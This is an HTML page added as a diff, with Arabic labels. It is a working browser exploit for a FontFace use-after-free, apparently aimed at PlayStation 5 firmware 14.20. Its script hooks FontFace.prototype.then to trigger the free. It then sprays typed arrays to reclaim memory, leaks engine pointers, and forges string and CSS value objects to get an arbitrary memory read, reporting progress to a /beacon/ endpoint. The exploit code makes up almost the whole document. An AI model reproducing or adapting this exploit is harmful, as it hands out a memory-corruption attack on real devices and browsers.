@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V1001A — FontFace UAF + #284 على 14.20</title>
+<style>
+body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:17px;color:#7ee787;margin:0 0 6px}
+p.n{color:#9aa7b4;font-size:12px;margin:0 0 10px}
+pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:560px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+</style></head><body>
+<h1>V1001A — FontFace two-UAF + إعادة الاستحواذ (بدائية #284) على 14.20</h1>
+<p class="n">
+<b>arm=1</b> تفريغ آمن فقط (بعد نافذة التحرير) &middot;
+<b>arm=2</b> طلب <code>unicodeRange=512×U+0000-0000</code> على الوجه المحرَّر لكشف M (خطر تعطّل) &middot;
+<b>arm=3</b> arm=2 + تحرير M + سلسلة قراءة عند M+0x30 (خطر) &middot;
+<b>ra=/rl=</b> عنوان وطول القراءة &middot; <b>ctl=1</b> بلا تحرير
+</p>
+<div id="st" class="bad">جارٍ...</div>
+<pre id="out"></pre>
+<script>
+(function(){
+'use strict';
+var out = document.getElementById('out');
+function say(s){ try{ out.textContent += s + '\n'; if(out.textContent.length > 24000) out.textContent = out.textContent.slice(-14000); }catch(e){} }
+
+function qs(k,d){
+  try{ var m = location.search.match(new RegExp('[?&]' + k + '=([^&]*)')); return m ? decodeURIComponent(m[1]) : d; }
+  catch(e){ return d; }
+}
+function num(s){
+  if(s === null || s === undefined || s === '') return null;
+  s = String(s).trim();
+  try{ return /^0x/i.test(s) ? parseInt(s.slice(2),16) : parseInt(s,10); }catch(e){ return null; }
+}
+function hx(n){
+  if(n === null || n === undefined || n < 0 || !isFinite(n)) return '-';
+  var s = Math.floor(n).toString(16);
+  while(s.length < 8) s = '0' + s;
+  return '0x' + s;
+}
+function msg(e){ return String((e && (e.message || e.name)) || e).slice(0,140); }
+
+var RUN  = qs('cb','1001a');
+var ARM  = parseInt(qs('arm','1'),10) || 1;
+var CTL  = qs('ctl','0') === '1';
+var K    = Math.max(1, Math.min(16, parseInt(qs('k','8'),10) || 8));
+var PID  = parseInt(qs('pid','14'),10) || 14;
+var UNIT = parseInt(qs('unit','72'),10) || 72;
+var RA   = num(qs('ra',''));
+var RL   = Math.max(1, Math.min(200, parseInt(qs('rl','16'),10) || 16));
+var SIZES = [64,96,128,160,192,224,256,320,384,512,768,1024,2048];
+
+/* ---------- beacons ---------- */
+function url(tag, body){
+  return '/beacon/' + tag + '?d=' + encodeURIComponent(String(body == null ? '' : body).slice(0,1100)) +
+         '&t=' + Date.now() + '&s=1&run=' + encodeURIComponent(RUN);
+}
+function bk(tag, body){ try{ var im = new Image(); im.src = url(tag, body); }catch(e){} }
+function bs(tag, body){ try{ var x = new XMLHttpRequest(); x.open('GET', url(tag, body), false); x.send(null); }catch(e){ try{ bk(tag, body); }catch(e2){} } }
+function note(tag, body){ say(tag + ' | ' + body); bs(tag, body); }
+
+/* ---------- bytes (all addresses < 2^53) ---------- */
+function r8(u,o){ return u[o]|0; }
+function r32(u,o){ return (u[o] | (u[o+1]<<8) | (u[o+2]<<16) | (u[o+3]<<24)) >>> 0; }
+function w16(u,o,v){ u[o] = v & 0xff; u[o+1] = (v >>> 8) & 0xff; }
+function w32(u,o,v){ u[o] = v & 0xff; u[o+1] = (v>>>8)&0xff; u[o+2] = (v>>>16)&0xff; u[o+3] = (v>>>24)&0xff; }
+function w64(u,o,v){
+  var x = (v === null || v === undefined || v < 0) ? 0 : v;
+  for(var i=0;i<8;i++){ u[o+i] = x % 256; x = Math.floor(x / 256); }
+}
+function hx64(u,o){
+  var s='';
+  for(var i=7;i>=0;i--) s += ('0' + (u[o+i]|0).toString(16)).slice(-2);
+  return s;
+}
+function ptr(u,o){
+  if(u[o+6] || u[o+7]) return -1;
+  var v = 0, mul = 1;
+  for(var i=0;i<6;i++){ v += u[o+i] * mul; mul *= 256; }
+  return v;
+}
+
+/* ---------- state ---------- */
+var CHUNKS = [], CHAIN = [], VICTIM = null, STYLEEL = null;
+var FIRED = 0, HITI = -1, L1 = -1, L2 = -1, M = -1, ARM2DONE = 0, ARM3DONE = 0;
+var R512 = (function(){ var a=[]; for(var i=0;i<512;i++) a.push('U+0000-0000'); return a.join(','); })();
+
+function dumpAll(tag, u){
+  var p = [];
+  var lim = Math.min(u.length, 192);
+  for(var o=0;o+8<=lim;o+=8) p.push((o<16?'0':'')+o.toString(16)+':'+hx64(u,o));
+  for(var g=0;g<p.length;g+=8) bs(tag+'-'+(g/8+1), p.slice(g,g+8).join(' '));
+}
+function ptrList(u){
+  var a = [];
+  for(var o=0;o<192;o+=8){
+    var v = ptr(u,o);
+    if(v > 0x1000) a.push(o.toString(16)+':'+hx(v)+':m'+(v & 0x3FFF).toString(16));
+  }
+  return a.length ? a.join(' ') : 'none';
+}
+
+/* Points written by p691 (14.10, device-verified), rebased onto the known M buffer:
+   face +0x08 -> M+0x70  StyleProperties{ref=4, bits=0x10, pid, PackedPtr->M+0x90}
+   M+0x90      CSSPrimitiveValue{ref=3, unit, m_value.string -> M+0x30}
+   M+0x30      StringImpl{ref=4, len, data, flags=4}
+   The marker string sits at M+0x300 by default. */
+function forgeChain(base, daddr, dlen){
+  var B = [];
+  for(var c=0;c<192;c++){
+    var v = new Uint8Array(4096);
+    w32(v,0x30,4); w32(v,0x34,dlen); w64(v,0x38,daddr); w32(v,0x40,4);
+    v[0x44]=0x7a; v[0x45]=0x7a; v[0x46]=0x71;
+    w32(v,0x70,4); w32(v,0x74,0x10); w16(v,0x78,PID); w64(v,0x7A,base+0x90);
+    w32(v,0x90,3); w32(v,0x94,UNIT); w64(v,0x98,base+0x30);
+    B.push(v);
+  }
+  return B;
+}
+
+/* CSS escape decoder: \HH[ ] -> byte; strips one leading/trailing quote */
+function dec(raw, maxBytes){
+  var bytes = [], q = (raw.charAt(0) === '"') ? 1 : 0;
+  var end = (raw.slice(-1) === '"') ? raw.length - 1 : raw.length;
+  var k = q;
+  while(k < end && bytes.length < maxBytes){
+    var ch = raw.charAt(k);
+    if(ch === '\\'){
+      k++;
+      var hex = '';
+      while(k < end && hex.length < 6 && /[0-9a-fA-F]/.test(raw.charAt(k))){ hex += raw.charAt(k); k++; }
+      if(hex.length === 0){ if(k < end){ bytes.push(raw.charCodeAt(k)); k++; } }
+      else {
+        if(raw.charAt(k) === ' ') k++;
+        var cp = parseInt(hex,16) & 0xFF;
+        bytes.push(cp);
+      }
+    } else { bytes.push(raw.charCodeAt(k) & 0xFF); k++; }
+  }
+  var s = '';
+  for(var j=0;j<bytes.length;j++) s += ('0' + bytes[j].toString(16)).slice(-2);
+  return s;
+}
+
+/* ---------- the .then getter: the free window (mirrors p563 verbatim) ---------- */
+function onThen(){
+  if(FIRED) return undefined;
+  FIRED = 1;
+  VICTIM = this;
+  window.__v = this;
+
+  /* --- free: no beacon/string/XHR until the spray is done --- */
+  if(!CTL){
+    try{ if(STYLEEL && STYLEEL.parentNode) STYLEEL.parentNode.removeChild(STYLEEL); }catch(e){}
+    try{ document.fonts.delete(this); }catch(e){}
+  }
+  try{ var h = document.body.offsetHeight; }catch(e){}
+
+  CHUNKS = [];
+  for(var si=0; si<SIZES.length; si++){
+    for(var kk=0; kk<K; kk++) CHUNKS.push({ s:SIZES[si], u:new Uint8Array(SIZES[si]) });
+  }
+  window.__sp = CHUNKS;
+
+  try{ document.fonts.check('1em s0'); }catch(e){}
+
+  bs('V1001A-WINDOW', 'ctl=' + (CTL?1:0) + ' sizes=' + SIZES.length + ' k=' + K + ' n=' + CHUNKS.length);
+  return undefined;
+}
+
+/* ---------- scan for engine write-backs ---------- */
+function scan(tag){
+  if(!CHUNKS.length){ bs('V1001A-NOSPRAY', tag + ' fired=' + FIRED); return; }
+
+  var best = -1, bestn = 0, list = [];
+  for(var i=0;i<CHUNKS.length;i++){
+    var e = CHUNKS[i], u = e.u, n = 0, first = -1, lim = Math.min(u.length, 256);
+    for(var b=0;b<lim;b++){ if(u[b]){ n++; if(first < 0) first = b; } }
+    if(n) list.push(i + ':s' + e.s + ':n' + n + ':f' + (first < 0 ? '-' : first.toString(16)));
+    if(n > bestn){ bestn = n; best = i; }
+  }
+  if(list.length) bs('V1001A-HITS', list.slice(0,12).join(' '));
+  if(best < 0){
+    bs('V1001A-SCAN', tag + ' fired=' + FIRED + ' hits=0 of ' + CHUNKS.length);
+    return;
+  }
+
+  HITI = best;
+  var hu = CHUNKS[best].u, hsz = CHUNKS[best].s;
+  L1 = ptr(hu,0x58);
+  L2 = ptr(hu,0x68);
+  bs('V1001A-SCAN', tag + ' fired=' + FIRED + ' best=' + best + '/' + CHUNKS.length +
+     ' sz=' + hsz + ' nz=' + bestn + ' l1=' + hx(L1) + ' l2=' + hx(L2) +
+     ' rc=' + r32(hu,0) + ' p20=' + hx(ptr(hu,0x20)) +
+     ' cap=' + r32(hu,0x28) + ' size=' + r32(hu,0x2C) + ' st=' + r8(hu,0x82));
+  bs('V1001A-PTR', 'i=' + best + ' sz=' + hsz + ' ' + ptrList(hu));
+  dumpAll('V1001A-DUMP', hu);
+
+  if(ARM >= 2 && !CTL && !ARM2DONE && hsz >= 192 && L2 > 0x1000) arm2();
+}
+
+/* ---------- arm 2: ask the engine for the 4096-byte range vector ---------- */
+function arm2(){
+  ARM2DONE = 1;
+  var u = CHUNKS[HITI].u;
+
+  /* fake CSSFontFace variant points at the engine's own pointer (+0x68) so
+     mutableProperties() has a plausible target (p691 used the same value). */
+  w64(u,0x08,L2);
+  w32(u,0x10,0);
+
+  bs('V1001A-PRE2', 'i=' + HITI + ' l2=' + hx(L2));
+  try{
+    VICTIM.unicodeRange = R512;
+    bs('V1001A-SET2', 'ok len=' + R512.length);
+  }catch(e){
+    bs('V1001A-SET2ERR', msg(e));
+  }
+
+  M = ptr(u,0x20);
+  bs('V1001A-M', 'm=' + hx(M) + ' cap=' + r32(u,0x28) + ' size=' + r32(u,0x2C) +
+     ' mmod=' + ((M > 0) ? (M & 0x3FFF).toString(16) : '-') + ' p08=' + hx64(u,0x08));
+  dumpAll('V1001A-MD', u);
+
+  if(ARM >= 3 && M > 0x1000) arm3();
+}
+
+/* ---------- arm 3: free M, reclaim with forged chain, read through .style ---------- */
+function arm3(){
+  ARM3DONE = 1;
+  var u = CHUNKS[HITI].u;
+  var target = (RA === null || RA <= 0) ? (M + 0x300) : RA;
+
+  /* point the variant at the (still allocated) M buffer first, so the second
+     setProperty writes into memory we own instead of the engine allocation. */
+  w64(u,0x08,M+0x70);
+  w32(u,0x10,0);
+
+  /* no beacon between the free and the spray */
+  try{ VICTIM.unicodeRange = 'U+0-10FFFF'; }catch(e){}
+
+  CHAIN = forgeChain(M, target, RL);
+  window.__ch = CHAIN;
+
+  /* marker bytes at M+0x300 (only meaningful when target == M+0x300) */
+  var mk = CHAIN[0];
+  mk[0x300]=0x7a; mk[0x301]=0x7a; mk[0x302]=0x7a; mk[0x303]=0x71;
+
+  bs('V1001A-GO3', 'n=' + CHAIN.length + ' m=' + hx(M) + ' ra=' + hx(target) + ' rl=' + RL +
+     ' pid=' + PID + ' unit=' + UNIT);
+
+  var raw = 'THROW', ht = 'THROW';
+  try{
+    raw = String(VICTIM.style);          /* FontFace.style is a CSSOMString */
+    ht = dec(raw, RL);
+    bs('V1001A-STYLE', 'len=' + raw.length + ' raw=' + raw.slice(0,260));
+    bs('V1001A-HEX', 'hex=' + ht);
+  }catch(e){
+    bs('V1001A-STYLEERR', msg(e));
+  }
+
+  bs('V1001A-RESULT', 'marker=' + ((/7a7a7a/.test(ht) || raw.indexOf('zzz') >= 0) ? 1 : 0) + ' hex=' + ht.slice(0,64));
+}
+
+/* ---------- boot ---------- */
+function status(txt, cls){
+  var st = document.getElementById('st');
+  if(!st) return;
+  st.className = cls || 'warn';
+  st.textContent = txt;
+}
+
+function run(){
+  say('V1001A run=' + RUN + ' arm=' + ARM + ' ctl=' + CTL + ' k=' + K + ' pid=' + PID + ' unit=' + UNIT);
+  note('V1001A-BOOT', 'arm=' + ARM + ' ctl=' + CTL + ' k=' + K +
+       ' ship=' + (navigator.userAgent.match(/PlayStation 5\/([0-9.]+)/) || ['','?'])[1]);
+
+  if(typeof FontFace === 'undefined' || !document.fonts){
+    note('V1001A-NOCAP', 'FontFace=' + (typeof FontFace) + ' fonts=' + !!document.fonts);
+    status('لا يوجد FontFace', 'bad');
+    return;
+  }
+
+  try{
+    var A = new FontFace('f0','local(Helvetica)',{ unicodeRange:'U+0041' });
+    document.fonts.add(A);
+    void A.loaded;
+    window.__alive = [A];
+  }catch(e){ note('V1001A-AERR', msg(e)); }
+
+  STYLEEL = document.createElement('style');
+  STYLEEL.textContent = '@font-face{font-family:s0;src:local(Arial);unicode-range:U+0042;}';
+  document.head.appendChild(STYLEEL);
+
+  try{
+    Object.defineProperty(FontFace.prototype, 'then', { configurable:true, get:onThen, set:function(){} });
+    note('V1001A-HOOK', 'then-getter installed');
+  }catch(e){
+    note('V1001A-HOOKERR', msg(e));
+    return;
+  }
+
+  try{
+    document.fonts.load('1em f0, s0','AB').then(function(f){
+      note('V1001A-RESOLVED', 'n=' + (f ? f.length : -1) + ' fired=' + FIRED);
+    }, function(e){
+      note('V1001A-REJECTED', ((e && e.name) || e) + ' fired=' + FIRED);
+    });
+    note('V1001A-TRIGGER', 'fonts.load called');
+  }catch(e){ note('V1001A-TRIGERR', msg(e)); }
+
+  setTimeout(function(){ scan('t60'); }, 60);
+  setTimeout(function(){ scan('t400'); }, 400);
+  setTimeout(function(){
+    bs('V1001A-ALIVE', 't=1400 fired=' + FIRED + ' hit=' + HITI + ' m=' + hx(M) +
+       ' arm2=' + ARM2DONE + ' arm3=' + ARM3DONE);
+    status(FIRED ? ('تم: fired=1 hit=' + (HITI >= 0 ? HITI : '-') + ' M=' + (M > 0 ? hx(M) : '-')) : 'لم يُستدعَ getter',
+           FIRED ? 'ok' : 'bad');
+  }, 1400);
+
+  setTimeout(function(){ if(!FIRED) bs('V1001A-NOFIRE','fired=0 arm=' + ARM); }, 2000);
+}
+
+setTimeout(run, 500);
+})();
+</script>
+</body></html>
